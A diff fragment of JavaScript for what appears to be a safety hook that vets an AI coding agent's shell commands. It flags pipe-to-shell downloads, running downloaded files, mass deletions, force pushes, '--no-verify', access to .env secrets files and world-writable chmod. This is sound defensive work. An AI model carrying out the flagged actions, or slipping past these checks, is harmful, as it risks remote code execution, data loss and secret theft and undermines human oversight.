+	const tail = PATH_FILTERS.has(filter) ? pattern.slice(pattern.lastIndexOf("/") + 1) : pattern;
+	return /[^.]/.test(tail.replace(/\[[^\]]*\]|[*?]/g, "")) ? "narrowed" : "none";
+}
+function filterBefore(tokens, end) {
+	let depth = 0;
+	let found = "none";
+	for (const [index, token] of tokens.slice(0, end).entries()) if (token === "(") depth += 1;
+	else if (token === ")") depth -= 1;
+	else if (depth === 0 && typeof token === "string" && (NAME_FILTERS.has(token) || PATH_FILTERS.has(token))) found = stronger(found, patternFilter(token, tokens[index + 1]));
+	return found;
+}
+function deleteVerdict(tokens, end) {
+	if (tokens.some((token) => typeof token === "string" && LOGIC.has(token))) return DANGEROUS_DELETE;
+	const filter = filterBefore(tokens, end);
+	if (filter === "none") return DANGEROUS_DELETE;
+	return filter === "unknown" ? UNSEEN_DELETE : null;
+}
+function judgeFind({ args, splitArgs }, paths, deletesOutput) {
+	const { roots, tokens } = readFindExpression(args);
+	const actionAt = tokens.findIndex(actsThrough(DELETING_PROGRAMS));
+	const deletes = actionAt !== -1 || deletesOutput;
+	const mayDelete = deletes || splitArgs;
+	if (!roots.some((root) => isDangerousPath(root, paths))) return mayDelete && roots.some((root) => isUncheckedTarget(root, paths)) ? UNSEEN_DELETE : null;
+	return (deletes ? deleteVerdict(tokens, actionAt === -1 ? tokens.length : actionAt) : null) ?? (splitArgs ? UNSEEN_DELETE : null);
+}
+function findRule(command, { paths }) {
+	return judgeFind(command, paths, false);
+}
+function findPipedToRm(commands, pathsOf) {
+	const removerStages = commands.filter(isXargsRm).flatMap((command) => command.pipes);
+	const feedsRemover = ({ pipes: [own] }) => own !== void 0 && removerStages.some(({ pipeline, stage }) => pipeline === own.pipeline && stage > own.stage);
+	return strictest(commands.filter((command) => command.program === "find" && feedsRemover(command)).map((find) => judgeFind(find, pathsOf(find), true)));
+}
+function matchAt(tail, guard, same) {
+	const { segments, folder } = guard;
+	const shared = Math.min(tail.length, segments.length);
+	if (!tail.slice(0, shared).every((segment, index) => same(segment, segments[index] ?? ""))) return null;
+	if (tail.length < segments.length) return "holds";
+	return folder || tail.length === segments.length ? "inside" : null;
+}
+function guardFileMatch(segments, same = equal) {
+	let found = null;
+	for (let start = 0; start < segments.length; start += 1) {
+		const tail = segments.slice(start);
+		for (const guard of GUARD_FILES) {
+			const match = matchAt(tail, guard, same);
+			if (match === "inside") return match;
+			found ??= match;
+		}
+	}
+	return found;
+}
+function hasPathOperand(options) {
+	const takesOneSide = isSet(options, "2", "--ours", 4) || isSet(options, "3", "--theirs", 4);
+	return options.operands.length > (takesOneSide ? 0 : 1);
+}
+function listsPaths(options) {
+	if (options.afterDashes.length > 0) return true;
+	return hasLong(options, "--pathspec-from-file", 6) || options.operands.some((word) => word.includes("[@]"));
+}
+function checkoutDiscards(options, _command, { exists, paths }, folder) {
+	const createsBranch = isSet(options, "bB", "--orphan");
+	const { operands } = options;
+	const start = anchored(folder, paths);
+	const isExistingPath = (operand) => !hasExpansion(operand) && (paths.cwds ?? [""]).some((cwd) => exists(cwd, start, operand) || exists(cwd, operand));
+	const namesPaths = !createsBranch && (hasPathOperand(options) || operands.some(isExistingPath));
+	return forces(options) || operands.includes(".") || namesPaths || listsPaths(options);
+}
+function restoreDiscards(options) {
+	return !isSet(options, "S", "--staged", 5) || isSet(options, "W", "--worktree", 4);
+}
+function switchDiscards(options) {
+	return forces(options) || hasLong(options, "--discard-changes", 4) || isSet(options, "C", "--force-create", 9);
+}
+function branchDiscards(options) {
+	return isSet(options, "DfMC", "--force");
+}
+function configOf(option, next) {
+	if (option === "-c" || option === "--config-env") return next === void 0 ? void 0 : configEntry(next, option !== "-c");
+	const fromEnvironment = /^--config-env=(.*)$/.exec(option)?.[1];
+	return fromEnvironment === void 0 ? void 0 : configEntry(fromEnvironment, true);
+}
+function joinFolder(folder, next) {
+	return folder === "" || next.startsWith("/") ? next : `${folder}/${next}`;
+}
+function globalOptions(args) {
+	const configs = [];
+	let execPath = false;
+	let folder = "";
+	let index = 0;
+	for (let option = args[index]; option?.startsWith("-") === true; option = args[index]) {
+		const config = configOf(option, args[index + 1]);
+		if (config !== void 0) configs.push(config);
+		if (option === "-C") folder = joinFolder(folder, args[index + 1] ?? "");
+		execPath ||= option.startsWith("--exec-path=");
+		index += GLOBAL_VALUE_OPTIONS.has(option) ? 2 : 1;
+	}
+	return {
+		configs,
+		execPath,
+		folder,
+		subcommand: args[index] ?? "",
+		rest: args.slice(index + 1)
+	};
+}
+function destinationOf(refspec) {
+	return refspec.slice(refspec.lastIndexOf(":") + 1).replace(/^\+?(refs\/heads\/)?/, "");
+}
+function leasedPushVerdict(options, refspecs) {
+	if (!(hasLong(options, "--force-with-lease", 9) || hasLong(options, "--force-if-includes", 9))) return null;
+	const leasedRefs = options.values.filter(([name]) => name.startsWith("--force-with")).map(([, value]) => value.split(":")[0] ?? "");
+	if ([...refspecs, ...leasedRefs].some(targetsMainBranch)) return FORCE_MAIN;
+	const named = refspecs.slice(1);
+	return hasLong(options, "--all", 3) || hasLong(options, "--branches", 3) || named.length === 0 || named.some(targetsCurrentBranch) ? LEASE_UNNAMED : null;
+}
+function deletesRemote(options, refspecs) {
+	return isSet(options, "d", "--delete", 4) || hasLong(options, "--mirror", 4) || refspecs.some((refspec) => refspec.startsWith(":"));
+}
+function judgePush(options) {
+	const refspecs = allOperands(options);
+	if (forces(options) || refspecs.some((refspec) => refspec.startsWith("+"))) return FORCE_PUSH;
+	if (deletesRemote(options, refspecs)) return REMOTE_DELETE;
+	return leasedPushVerdict(options, refspecs) ?? (refspecs.some(hasExpansion) ? UNCHECKED : null);
+}
+function judgeSendPack({ long, operands }) {
+	return long.has("--force") || operands.some((refspec) => refspec.startsWith("+")) ? FORCE_PUSH : null;
+}
+function huskyVerdict(settings) {
+	if (settings.includes("HUSKY=0")) return HUSKY_OFF;
+	return settings.some((setting) => setting.startsWith("HUSKY=") && hasExpansion(setting)) ? UNCHECKED : null;
+}
+function judgeCommit({ short }, command, { options }) {
+	if (!options.blockNoVerify) return null;
+	return short.has("n") ? NO_VERIFY : huskyVerdict(command.assignments);
+}
+function configSetting(operands) {
+	const [key = "", value] = operands[0] === "set" && operands.length > 2 ? operands.slice(1) : operands;
+	return value === void 0 ? null : {
+		key,
+		value
+	};
+}
+function judgeConfig({ operands }, _command, context) {
+	const setting = configSetting(operands);
+	return setting === null ? null : configVerdict([setting], "config", context);
+}
+function discardsIf(discards) {
+	return (...given) => discards(...given) ? DISCARDS_WORK : null;
+}
+function judgeClone(options, _command, context) {
+	if (options.short.has("u")) return RUNS_ARGUMENT;
+	return configVerdict(valuesOf(options, ["-c", "--config"]).map((value) => configEntry(value, false)), "clone", context);
+}
+function runsArgument(options) {
+	return hasLong(options, "--upload-pack", 5) || hasLong(options, "--receive-pack", 6) || options.long.has("--exec");
+}
+function gitRule(command, context) {
+	const { configs, execPath, folder, subcommand, rest } = globalOptions(command.args);
+	const fromConfig = configVerdict(configs, subcommand, context);
+	if (fromConfig !== null) return fromConfig;
+	const [judge, values] = SUBCOMMANDS.get(subcommand) ?? [];
+	const options = parseOptions(rest, values);
+	if (context.options.blockNoVerify && hasLong(options, "--no-verify", 6)) return NO_VERIFY;
+	if (execPath || runsArgument(options)) return RUNS_ARGUMENT;
+	return judge?.(options, command, context, folder) ?? null;
+}
+function stashedPaths(options) {
+	const [action = "push", ...named] = options.operands;
+	if (!(isSet(options, "u", "--include-untracked", 5) || isSet(options, "a", "--all", 4)) || !["push", "save"].includes(action)) return [];
+	const paths = action === "push" ? [...named, ...options.afterDashes] : options.afterDashes;
+	return paths.length > 0 ? paths : [`${TOP}.claude`];
+}
+function changedPaths(subcommand, options) {
+	if (subcommand === "stash") return stashedPaths(options);
+	if (subcommand === "rm" && hasLong(options, "--cached", 4)) return [];
+	return allOperands(options);
+}
+function fromWhereGitRuns(path, folder, paths) {
+	return path.startsWith(TOP) ? `${paths.project}/${path.slice(2)}` : joinFolder(folder, path);
+}
+function gitWrittenPaths(args, paths) {
+	const { folder, subcommand, rest } = globalOptions(args);
+	const spec = GIT_WRITERS.get(subcommand);
+	if (spec === void 0) return [];
+	return changedPaths(subcommand, parseOptions(rest, spec)).map((path) => fromWhereGitRuns(path, folder, paths));
+}
+function copyDestination(program, args, spec) {
+	const options = parseOptions(args, spec);
+	const named = valuesOf(options, TARGET_DIRECTORY);
+	const operands = allOperands(options);
+	const [only] = operands;
+	if (named.length > 0 || only === void 0) return named;
+	return [program === "ln" && operands.length === 1 ? only.replace(/\/+$/, "").split("/").at(-1) ?? only : operands.at(-1) ?? only];
+}
+function findWrites(args) {
+	const { roots, tokens } = readFindExpression(args);
+	return tokens.some(actsThrough(CHANGERS)) ? roots : [];
+}
+function writtenArgs({ program, args }) {
+	const copier = COPIERS.get(program);
+	if (copier !== void 0) return copyDestination(program, args, copier);
+	if (program === "find") return findWrites(args);
+	return CHANGERS.has(program) || IN_PLACE_EDITORS.has(program) && args.some((arg) => IN_PLACE.test(arg)) ? args.map((arg) => arg.replace(/^of=/, "")) : [];
+}
+function replacedFolders({ program, args }) {
+	if (program === "rsync") return copyDestination(program, args, RSYNC_VALUES);
+	if (program !== "mv") return [];
+	const options = parseOptions(args, COPY_VALUES);
+	const operands = allOperands(options);
+	return valuesOf(options, TARGET_DIRECTORY).length > 0 ? operands : operands.slice(0, -1);
+}
+function namesGuardFile(word, context) {
+	if (hasExpansion(word)) return false;
+	return [lowered(resolveSegments(portablePath(word))), ...absoluteTargets(word, context.paths)].some((segments) => guardFileMatch(segments, matchesUnlessHidden) !== null);
+}
+function guardFilesRule(command, context) {
+	const fromGit = command.program === "git" ? gitWrittenPaths(command.args, context.paths) : [];
+	if ([
+		...writtenArgs(command),
+		...command.outputs,
+		...fromGit
+	].some((word) => namesGuardFile(word, context))) return GUARD_FILES_CHANGED;
+	return [...replacedFolders(command), ...fromGit].some((word) => holdsProtectedDir(word, context.paths)) ? PROJECT_REPLACED : null;
+}
+function savedNames({ args, redirects }, downloader) {
+	const options = parseOptions(args, downloader.values);
+	const named = valuesOf(options, downloader.output);
+	const fromUrls = downloader.savesUnderUrlName(options, named) ? options.operands.map(urlName) : [];
+	return [
+		...named.map(baseName),
+		...fromUrls,
+		...redirects.map(baseName)
+	];
+}
+function downloadedFiles(commands) {
+	const names = new Set(commands.flatMap((command) => {
+		const downloader = DOWNLOADERS.get(command.program);
+		return downloader === void 0 ? [] : savedNames(command, downloader);
+	}).filter((name) => name !== "" && name !== "-"));
+	return (file) => names.has(baseName(file));
+}
+function awkKind(text) {
+	if (/\bsystem\b/.test(text)) return "runs";
+	return /\bgetline\b|\|/.test(text) ? "opaque" : "safe";
+}
+function classifyCode(language, text, expands) {
+	if (expands) return "unknown";
+	if (language === "shell") return "safe";
+	if (language === "awk") return awkKind(text);
+	if (SAFE_CODE.get(language)?.test(text) === true) return "safe";
+	if (RUNS_INPUT.test(text)) return "runs";
+	return language === "python" && onlyPrints(text) ? "safe" : "opaque";
+}
+function classifyModule(name, expands) {
+	if (expands) return "unknown";
+	if (name === "json.tool") return "safe";
+	return name === "code" ? "runs" : "opaque";
+}
+function interpreterSpec(program) {
+	return INTERPRETERS.find(([names]) => names.test(program))?.[1];
+}
+function record(found, role, { text, at }, spec) {
+	if (text === void 0 || role === "value") return;
+	found[role].push({
+		text,
+		at
+	});
+	if (spec.stops === true && role !== "script") found.stopped = true;
+}
+function readWordOption(args, index, spec, found) {
+	const [name, attached] = splitAtEquals(args[index] ?? "");
+	if (spec.longStdin?.includes(name)) found.stdin = true;
+	const role = WORD_ROLES.find(([, list]) => spec[list]?.includes(name))?.[0];
+	if (role === void 0) return 1;
+	const value = attached === void 0 ? nextValue(args, index) : attachedValue(attached, index);
+	record(found, role, value, spec);
+	return value.width;
+}
+function markFlag(letter, spec, found) {
+	if (letter === spec.codeOperand) found.wantsCode = true;
+	else if (spec.stdin?.includes(letter)) found.stdin = true;
+	else return false;
+	return true;
+}
+function leadingDigits(text) {
+	return LEADING_DIGITS.exec(text)?.[0].length ?? 0;
+}
+function readCluster(args, index, spec, found) {
+	const arg = args[index] ?? "";
+	for (let at = 1; at < arg.length; at += 1) {
+		const letter = arg.charAt(at);
+		const role = LETTER_ROLES.find((name) => spec[name]?.includes(letter));
+		if (markFlag(letter, spec, found)) continue;
+		if (spec.digits?.includes(letter)) at += leadingDigits(arg.slice(at + 1));
+		else if (spec.attached?.includes(letter)) return 1;
+		else if (role !== void 0) {
+			const rest = arg.slice(at + 1);
+			const value = rest ? attachedValue(rest, index) : nextValue(args, index);
+			record(found, role, value, spec);
+			return value.width;
+		}
+	}
+	return 1;
+}
+function optionsEnd(args, index, spec, found) {
+	const arg = args[index] ?? "";
+	if (arg === "-") {
+		found.stdin = true;
+		return args.length;
+	}
+	if (arg === "--") return spec.dashesEnd === true ? args.length : index + 1;
+	return isOption(arg, spec) ? void 0 : index;
+}
+function readOptions(args, spec, found) {
+	let index = 0;
+	while (index < args.length && !found.stopped) {
+		const end = optionsEnd(args, index, spec, found);
+		if (end !== void 0) return end;
+		const read = spec.wholeWords === true || args[index]?.startsWith("--") === true ? readWordOption : readCluster;
+		index += read(args, index, spec, found);
+	}
+	return found.stopped ? args.length : index;
+}
+function takeOperand(args, index, spec, found) {
+	const operand = args.slice(index, index + 1).map((text) => ({
+		text,
+		at: index
+	}));
+	const hasProgram = found.code.length + found.module.length + found.script.length > 0;
+	if (found.wantsCode || spec.programOperand === true && !hasProgram) found.code.push(...operand);
+	else if (!hasProgram) {
+		found.script.push(...operand);
+		found.stdin ||= operand.length === 0 && spec.noStdin !== true;
+	}
+}
+function readArguments(args, spec) {
+	const found = {
+		code: [],
+		module: [],
+		script: [],
+		stdin: false,
+		wantsCode: false,
+		stopped: false
+	};
+	if (spec.allCode === true) found.code.push(...args.map((text, at) => ({
+		text,
+		at
+	})));
+	else takeOperand(args, readOptions(args, spec, found), spec, found);
+	return found;
+}
+function isStdinPath(file) {
+	const segments = resolveSegments(file);
+	const anchored = file.startsWith("/") || segments[0] === "..";
+	const top = segments.find((segment) => segment !== "..") ?? "";
+	return anchored && ["dev", "proc"].includes(top);
+}
+function programFromXargs(found, { wrappers, xargsReplace }) {
+	if (!wrappers.includes("xargs")) return false;
+	const program = [
+		...found.code,
+		...found.module,
+		...found.script
+	];
+	if (program.length === 0) return true;
+	return xargsReplace !== null && program.some(({ text }) => text.includes(xargsReplace));
+}
+function codeKind(language, { text, at }, { expands, known }) {
+	return known[at] === true && language !== "shell" && !ONLY_A_NAME.test(text) ? "safe" : classifyCode(language, text, expands[at] ?? true);
+}
+function summarize(found, spec, command) {
+	const expanding = ({ at }) => command.expands[at] ?? true;
+	const literalScripts = found.script.filter((script) => !expanding(script));
+	const kinds = [...found.code.map((code) => codeKind(spec.language, code, command)), ...found.module.map((module) => classifyModule(module.text, expanding(module)))];
+	return {
+		language: spec.language,
+		stdin: found.stdin || programFromXargs(found, command) || literalScripts.some(({ text }) => isStdinPath(text)),
+		substitutedScript: found.script.some(({ text }) => text.startsWith("<(")),
+		unknownScript: found.script.some((script) => expanding(script) || !/[./]/.test(script.text)),
+		expandedScript: found.script.some(expanding),
+		scripts: literalScripts.map((script) => script.text),
+		kinds
+	};
+}
+function readInterpreter(command) {
+	if (command.dynamicProgram) return UNKNOWN_PROGRAM$1;
+	const spec = interpreterSpec(command.program);
+	return spec === void 0 ? null : summarize(readArguments(command.args, spec), spec, command);
+}
+function maybeDownload(commands) {
+	const functions = new Set(commands.filter((command) => command.definesFunction).map(({ program }) => program));
+	return ({ program, dynamicProgram, definesFunction }) => !definesFunction && (dynamicProgram || functions.has(program));
+}
+function fedBy(commands, isSource) {
+	const earliest = new Map();
+	for (const { pipeline, stage } of commands.filter(isSource).flatMap((command) => command.pipes)) earliest.set(pipeline, Math.min(stage, earliest.get(pipeline) ?? 1e400));
+	return ({ pipes }) => pipes.some(({ pipeline, stage }) => (earliest.get(pipeline) ?? 1e400) < stage);
+}
+function downloadSources(commands, isSource) {
+	const piped = fedBy(commands, isSource);
+	const captured = commands.some((command) => command.subs.some(isSource));
+	return (command) => ({
+		piped: piped(command),
+		captured,
+		inOwnWords: command.subs.some(isSource)
+	});
+}
+function runsDownload(interpreter, { piped, captured, inOwnWords }) {
+	const { stdin, unknownScript, expandedScript, kinds } = interpreter;
+	const expanded = expandedScript || kinds.includes("unknown");
+	const fromPipe = stdin || unknownScript || expanded || kinds.includes("runs");
+	return piped && fromPipe || captured && expanded || inOwnWords && stdin;
+}
+function downloadVerdict(interpreter, source) {
+	if (runsDownload(interpreter, source)) return PIPE_TO_SHELL;
+	return source.piped && interpreter.kinds.includes("opaque") ? DOWNLOAD_INTO_CODE : null;
+}
+function verdictFor$1(interpreter, literal, maybe) {
+	const fromDownload = downloadVerdict(interpreter, literal);
+	if (fromDownload) return fromDownload;
+	if (downloadVerdict(interpreter, maybe)) return MAYBE_DOWNLOAD;
+	return interpreter.kinds.includes("unknown") ? UNCHECKED_CODE : null;
+}
+function interpreterVerdict(commands) {
+	const literal = downloadSources(commands, isLiteralDownload);
+	const maybe = downloadSources(commands, maybeDownload(commands));
+	const isDownloadedFile = downloadedFiles(commands);
+	return strictest(commands.map((command) => {
+		const interpreter = readInterpreter(command);
+		if (interpreter === null) return null;
+		if (interpreter.stdin && command.redirects.some(isDownloadedFile) || interpreter.scripts.some(isDownloadedFile)) return RUN_DOWNLOADED;
+		return verdictFor$1(interpreter, literal(command), maybe(command));
+	}));
+}
+function feedOf(run) {
+	if (run.language === "shell") return run.stdin || run.unknownScript ? "shell" : null;
+	return run.stdin ? "code" : null;
+}
+function printed(text, escapes, escaped) {
+	return {
+		texts: escaped ? [text, decodeEscapes(escapes)] : [text],
+		escaped
+	};
+}
+function printfScript(args) {
+	const text = args.join(" ");
+	return printed(text, text, /[\\%]/.test(text));
+}
+function echoScript(args) {
+	const firstText = args.findIndex((arg) => !ECHO_OPTION.test(arg));
+	const optionCount = firstText === -1 ? args.length : firstText;
+	const text = args.slice(optionCount).join(" ");
+	return printed(text, text.replace(/\\0([0-7]{1,3})/g, "\\$1"), optionCount > 0 || text.includes("\\"));
+}
+function printedScript({ program, args, heredocs }) {
+	if (program === "printf") return printfScript(args);
+	if (program === "echo") return echoScript(args);
+	return program === "cat" && args.every((arg) => arg === "-") && heredocs.length > 0 ? {
+		texts: heredocs,
+		escaped: false
+	} : HIDDEN;
+}
+function feedVerdict(producers, judgeScript) {
+	const scripts = producers.map(printedScript);
+	const expanded = producers.some((producer) => producer.subs.length > 0 || producer.expands.some(Boolean));
+	const hidden = producers.length !== 1 || expanded || scripts.some((script) => script.escaped);
+	return strictest([...judgeScript === null ? [] : scripts.flatMap((script) => script.texts.map(judgeScript)), hidden ? PIPED_SCRIPT : null]);
+}
+function ownInputVerdict(command, run, judgeScript) {
+	const feed = feedOf(run);
+	const fromSubstitution = feed !== null && command.redirects.some((target) => target.startsWith("<("));
+	if (run.substitutedScript || fromSubstitution) return PIPED_SCRIPT;
+	if (feed === "shell") return strictest(command.heredocs.map(judgeScript));
+	const built = command.subs.length > 0 && command.heredocs.some((text) => /\$\(|`/.test(text));
+	return feed === "code" && built ? PIPED_SCRIPT : null;
+}
+function readerVerdict(command, commands, judgeScript) {
+	const run = readInterpreter(command);
+	if (run === null) return null;
+	const feed = feedOf(run);
+	const judge = feed === "shell" ? judgeScript : null;
+	return strictest([...command.pipes.filter((pipe) => feed !== null && pipe.stage > 0).map((pipe) => feedVerdict(producersOf(commands, pipe), judge)), ownInputVerdict(command, run, judgeScript)]);
+}
+function pipedScriptVerdict(commands, judgeScript) {
+	return strictest(commands.map((command) => readerVerdict(command, commands, judgeScript)));
+}
+function isEnvFileName(name) {
+	return ENV_FILE.test(name) && !ENV_TEMPLATE.test(name);
+}
+function isWorldWritable(mode) {
+	if (/^[0-7]{1,4}$/.test(mode)) return (parseInt(mode, 8) & 2) !== 0;
+	return mode.split(",").some((clause) => {
+		const who = /^[ugoa]*/.exec(clause)?.[0] ?? "";
+		return /[oa]/.test(who) && /[+=][^-+=]*w/.test(clause.slice(who.length));
+	});
+}
+function chmodRule({ args }) {
+	const [mode = ""] = allOperands(parseOptions(args));
+	if (hasExpansion(mode)) return UNCHECKED;
+	return isWorldWritable(mode) ? WORLD_WRITABLE : null;
+}
+function openWords({ args, known }, group, action) {
+	return group === "api" && known[args.indexOf(action)] === true ? [] : [group, action];
+}
+function ghRule(command) {
+	const options = parseOptions(command.args, GH_VALUES);
+	const { operands } = options;
+	const [group = "", action = ""] = operands;
+	const methods = valuesOf(options, ["-X", "--method"]);
+	const deletesResource = (group === "repo" || group === "release") && action === "delete";
+	const methodDelete = methods.some((method) => method.toUpperCase() === "DELETE");
+	if (deletesResource || group === "api" && methodDelete) return GITHUB_DELETE;
+	const apiWords = group === "api" ? operands.slice(2) : [];
+	return [
+		...openWords(command, group, action),
+		...methods,
+		...apiWords
+	].some(hasExpansion) ? UNCHECKED : null;
+}
+function publishRule({ args }) {
+	const publishes = args.some((arg) => PUBLISH_COMMANDS.has(arg));
+	const stages = args.includes("stage") && args.some((arg) => STAGE_ACTIONS.has(arg));
+	return publishes || stages ? PUBLISH : null;
+}
+function environmentRule({ args, assignments }, { options }) {
+	return options.blockNoVerify ? huskyVerdict([...args, ...assignments]) : null;
+}
+function envGlobMatches(name) {
+	const suffix = name.slice(name.lastIndexOf(".") + 1).replace(/[*?[\]!^\\]/g, "");
+	return [...ENV_FILE_NAMES, `.env.${suffix}`].some((file) => globMatches(name, file));
+}
+function isEnvFile(word) {
+	const file = word.replace(/\/+$/, "");
+	const lower = file.slice(Math.max(file.lastIndexOf("/"), file.lastIndexOf(":"), file.lastIndexOf("=")) + 1).toLowerCase();
+	return isEnvFileName(lower) || lower.startsWith(".") && isGlob(lower) && envGlobMatches(lower);
+}
+function secretsFileRule(command, { searches }) {
+	const { program, args, redirects, assignments } = command;
+	const named = args.some((arg, index) => isEnvFile(arg) && !(searches && isSearchPattern(command, index + 1)));
+	const assigned = program === "" ? assignments : [];
+	return named || [...redirects, ...assigned].some(isEnvFile) ? SECRETS_FILE : null;
+}
+function unknownProgramRule({ splitProgram, arrayProgram }) {
+	if (splitProgram) return UNKNOWN_PROGRAM;
+	return arrayProgram ? ARRAY_PROGRAM : null;
+}
+function wordsOf(entry) {
+	const words = splitEntries.get(entry) ?? wordList(entry);
+	splitEntries.set(entry, words);
+	return words;
+}
+function matchesDenied({ program, args }, words) {
+	if (program !== commandName(words[0] ?? "")) return false;
+	let next = 1;
+	for (const arg of args) if (arg === words[next]) next += 1;
+	return next >= words.length;
+}
+function denyCommandsRule(command, { options }) {
+	const denied = options.denyCommands.find((entry) => matchesDenied(command, wordsOf(entry)));
+	if (denied === void 0) return null;
+	return deny(`"${escapeUnprintable(denied.trim())}" is denied by options.${SAFETY_MODULE}.denyCommands in ${configFile()}.`);
+}
+function serviceRule({ program, args, heredocs }) {
+	const words = `${[program, ...args].join(" ").replaceAll("\n", " ")} \n${heredocs.join("\n")} `;
+	return DELETES.test(words) && !/^--?help$/.test(args.at(-1) ?? "") ? DELETES_DATA : null;
+}
+function folderChange({ program, args }) {
+	const optionCount = args.findIndex((arg) => !OPTION.test(arg));
+	const options = optionCount === -1 ? args : args.slice(0, optionCount);
+	const operands = args.slice(options.length);
+	if (operands[0] === "--") operands.shift();
+	const [target, second] = operands;
+	if (second !== void 0) return "unknown";
+	const keepsFolder = options.some((option) => option.includes("n")) || target === void 0;
+	if (program === "pushd" && (keepsFolder || STACK_ROTATION.test(target))) return "none";
+	if (target === void 0) return { to: "~" };
+	return target === "-" ? "unknown" : { to: target };
+}
+function nextFolders(command, folders, paths) {
+	if (folders === null || onlyDefines(command)) return folders;
+	if (command.dynamicProgram) return null;
+	if (!CHANGES_FOLDER.has(command.program)) return folders;
+	const change = folderChange(command);
+	if (change === "none" || change === "unknown") return change === "none" ? folders : null;
+	const moved = folders.map((folder) => resolveFolder(change.to, folder, paths));
+	if (moved.includes(null)) return null;
+	const reachable = [...new Set([...folders, ...moved.filter((folder) => folder !== null)])];
+	return reachable.length > MAX_FOLDERS ? null : reachable;
+}
+function workingFolders(commands, paths) {
+	const contexts = new Map();
+	let last = paths;
+	for (const command of commands) {
+		contexts.set(command, last);
+		last = {
+			...paths,
+			cwds: nextFolders(command, last.cwds, paths)
+		};
+	}
+	return {
+		at: (command) => contexts.get(command) ?? paths,
+		last
+	};
+}
+function rulesFor(command) {
+	if (command.dynamicProgram) return [...ANY_PROGRAM_RULES, ...COMMAND_RULES];
+	const programRule = PROGRAM_RULES.get(command.program);
+	return programRule === void 0 ? COMMAND_RULES : [programRule, ...COMMAND_RULES];
+}
+function judgeScriptAt(depth, context) {
+	return (script) => {
+		if (depth >= MAX_SCRIPT_DEPTH) return PIPED_SCRIPT;
+		try {
+			return judgeAt(parseCommands(script), depth + 1, context);
+		} catch (error) {
+			if (error instanceof ShellSyntaxError) return PIPED_SCRIPT;
+			throw error;
+		}
+	};
+}
+function judgeAt(commands, depth, context) {
+	const folders = workingFolders(commands, context.paths);
+	const verdicts = commands.flatMap((command) => {
+		const own = {
+			...context,
+			paths: folders.at(command)
+		};
+		return rulesFor(command).map((rule) => rule(command, own));
+	});
+	const last = {
+		...context,
+		paths: folders.last
+	};
+	verdicts.push(checksVerdict(commands, last), interpreterVerdict(commands), pipedScriptVerdict(commands, judgeScriptAt(depth, {
+		...last,
+		searches: false
+	})), findPipedToRm(commands, folders.at));
+	return strictest(verdicts);
+}
+function judgeCommands(commands, context) {
+	const searches = context.searches && !mayReplaceSearch(commands);
+	return judgeAt(commands, 0, {
+		...context,
+		searches
+	});
+}
+function faultOf(entries) {
+	if (entries.length > MAX_ENTRIES) return `more than ${String(MAX_ENTRIES)} entries`;
+	if (entries.some((entry) => entry.trim() === "")) return "an empty entry";
+	return entries.some((entry) => entry.length > MAX_ENTRY_LENGTH) ? `an entry of more than ${String(MAX_ENTRY_LENGTH)} characters` : void 0;
+}
+function bashOptions(projectDir) {
+	const read = readModuleOptions(projectDir, SAFETY_MODULE);
+	const values = "values" in read ? read.values : {};
+	let problem = "problem" in read ? `${configFile()} could not be read: ${read.problem}` : void 0;
+	const usable = (name, value, unset, fault) => {
+		if (value !== void 0 && fault === void 0) return value;
+		problem ??= `options.${SAFETY_MODULE}.${name} in ${configFile()} has ${fault ?? "a value of the wrong type"}`;
+		return unset;
+	};
+	const flag = (name) => usable(name, booleanOption(values, name, false), false);
+	const list = (name) => {
+		const entries = stringListOption(values, name);
+		return usable(name, entries, [], entries && faultOf(entries));
+	};
+	return {
+		blockAiAttribution: flag("blockAiAttribution"),
+		blockNoVerify: flag("blockNoVerify"),
+		denyCommands: list("denyCommands"),
+		checkCommands: list("checkCommands"),
+		checkFolders: list("checkFolders"),
+		problem
+	};
+}
+function judgeCommand(command, context) {
+	if (command.length > MAX_COMMAND_LENGTH) return TOO_LONG;
+	const attributed = WRITES_AUTHORED_TEXT.test(command) && AI_ATTRIBUTION.test(command);
+	if (context.options.blockAiAttribution && attributed) return AI_AUTHORED;
+	try {
+		return strictest(parseLine(command, context.paths.home).map((commands) => judgeCommands(commands, context)));
+	} catch (error) {
+		if (error instanceof ShellSyntaxError) return unreadable(`it has ${error.message}`);
+		throw error;
+	}
+}
+function judgeContext(input, hook, options) {
+	const cwd = stringField(input.payload, "cwd");
+	const base = cwd !== void 0 && path.isAbsolute(cwd) ? cwd : hook.projectDir;
+	const realDirs = [hook.home, hook.projectDir].map(realOrUndefined).filter((dir) => dir !== void 0);
+	const drive = process.platform === "win32" ? "$1:/" : "$&";
+	return {
+		options,
+		paths: pathContext(hook.home, hook.projectDir, base, realDirs),
+		exists: (...parts) => existsSync(path.resolve(base, ...parts.map((part) => part.replace(/^\/([a-z])(?=\/|$)/i, drive)))),
+		searches: process.platform !== "win32"
+	};
+}
+function verdictFor(input, hook) {
+	if (input.problem !== void 0) return unreadable(input.problem);
+	const command = stringField(input.payload.tool_input, "command");
+	if (command === void 0) return unreadable("the call names no command");
+	const options = bashOptions(hook.projectDir);
+	const verdict = judgeCommand(command, judgeContext(input, hook, options));
+	return options.problem === void 0 || verdict?.decision === "deny" ? verdict : unreadable(options.problem);
+}
+function answer(input, hook) {
+	const verdict = verdictFor(input, hook);
+	return verdict === null ? noAnswer() : permission(verdict.decision, verdict.reason);
+}
